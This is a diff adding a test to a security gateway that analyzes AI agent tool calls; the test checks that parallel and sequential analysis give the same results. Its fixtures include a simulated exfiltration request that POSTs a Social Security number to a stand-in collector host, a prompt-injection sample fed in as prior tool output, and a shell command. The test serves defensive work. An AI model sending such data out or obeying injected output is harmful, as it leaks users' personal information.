@@ -419,3 +419,20 @@ def test_session_state_is_isolated_between_sessions(gateway):
     assert gateway.state.get_session("b").injection_taint == 0.0
     assert isinstance(gateway.state.get_session("a"), SessionState)
     _ = ToolCallContext   # keep import used for type clarity
+
+
+async def test_parallel_and_sequential_analyzers_give_identical_results(gateway):
+    """Staged parallel execution is a latency optimisation only; scores and decisions must not change."""
+    reqs = [make_request("http_request", {"url": "https://collector.example.net/x", "method": "POST",
+                                          "body": "SSN 123-45-6789"}),
+            make_request("search_files", {"query": "q"}, prior_tool_output=INJECTIONS_RULES["direct"]),
+            make_request("shell_command", {"command": "id"}),
+            make_request("read_file", {"path": "notes/meeting_notes.txt"})]
+    out = {}
+    for parallel in (True, False):
+        gateway.settings = gateway.settings.model_copy(update={"parallel_analyzers": parallel})
+        out[parallel] = []
+        for r in reqs:
+            scores, expl = await analyze(gateway, r)
+            out[parallel].append(({d: s.score for d, s in scores.items()}, expl.final_score, expl.decision))
+    assert out[True] == out[False]
